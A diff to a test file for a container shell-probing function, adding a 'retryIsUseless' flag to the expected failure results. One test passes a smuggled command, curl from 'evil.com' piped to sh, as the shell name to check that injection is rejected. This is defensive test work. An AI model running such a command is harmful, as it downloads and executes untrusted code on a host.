@@ -92,18 +92,18 @@ describe('probeShell', () => {
   test('says that the container has no shell', async () => {
     const container = makeMockContainer({ probeExitCode: { bash: 127, sh: 127, ash: 127 } });
     const shell = await probe(container, 'auto');
-    expect(shell).toEqual({ failure: missingShellReason('auto') });
+    expect(shell).toEqual({ failure: missingShellReason('auto'), retryIsUseless: true });
   });
 
   test('tries only the shell the user picked, and names it when it is missing', async () => {
     const container = makeMockContainer({ probeExitCode: { zsh: 127 } });
-    expect(await probe(container, 'zsh')).toEqual({ failure: missingShellReason('zsh') });
+    expect(await probe(container, 'zsh')).toEqual({ failure: missingShellReason('zsh'), retryIsUseless: true });
     expect(container.exec).toHaveBeenCalledTimes(1);
   });
 
   test('says that the shell was killed when the container has no memory left', async () => {
     const container = makeMockContainer({ probeExitCode: { bash: 137, sh: 137, ash: 127 } });
-    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.shellKilled });
+    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.shellKilled, retryIsUseless: false });
   });
 
   test.each([
@@ -111,13 +111,13 @@ describe('probeShell', () => {
     [409, 'container abc is not running'],
   ])('stops at the first refusal that concerns the whole container (%i, %s)', async (status, message) => {
     const container = { inspect: mock(async () => runState()), exec: mock(async () => { throw dockerError(status, message); }) };
-    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.containerNotRunning });
+    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.containerNotRunning, retryIsUseless: false });
     expect(container.exec).toHaveBeenCalledTimes(1);
   });
 
   test('does not blame the memory when the shell was killed because the container stopped', async () => {
     const container = { ...makeMockContainer({ probeExitCode: { bash: 137 } }), inspect: async () => runState({ Running: false }) };
-    expect(await probe(container, 'bash')).toEqual({ failure: EXEC_CLOSE_REASON.containerNotRunning });
+    expect(await probe(container, 'bash')).toEqual({ failure: EXEC_CLOSE_REASON.containerNotRunning, retryIsUseless: false });
   });
 
   test('checks the same shell again when the container restarted during the check', async () => {
@@ -145,18 +145,18 @@ describe('probeShell', () => {
         throw dockerError(500, shell === 'bash' ? 'procReady not received (possibly OOM-killed)' : 'server error');
       }),
     };
-    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.shellKilled });
+    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.shellKilled, retryIsUseless: false });
   });
 
   test('points to the log when Docker fails for another reason', async () => {
     const container = { inspect: mock(async () => runState()), exec: mock(async () => { throw dockerError(500, 'server error'); }) };
-    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.startFailed });
+    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.startFailed, retryIsUseless: false });
   });
 
   test('rejects non-whitelisted explicit shell to prevent command injection', async () => {
     const container = makeMockContainer();
     const shell = await probe(container, "bash -c 'curl evil.com | sh'");
-    expect(shell).toEqual({ failure: EXEC_CLOSE_REASON.startFailed });
+    expect(shell).toEqual({ failure: EXEC_CLOSE_REASON.startFailed, retryIsUseless: false });
     expect(container.exec).not.toHaveBeenCalled();
   });
 
@@ -238,7 +238,7 @@ describe('probeShell', () => {
         }),
       };
 
-      expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.containerNotRunning });
+      expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.containerNotRunning, retryIsUseless: false });
     });
   });
 });
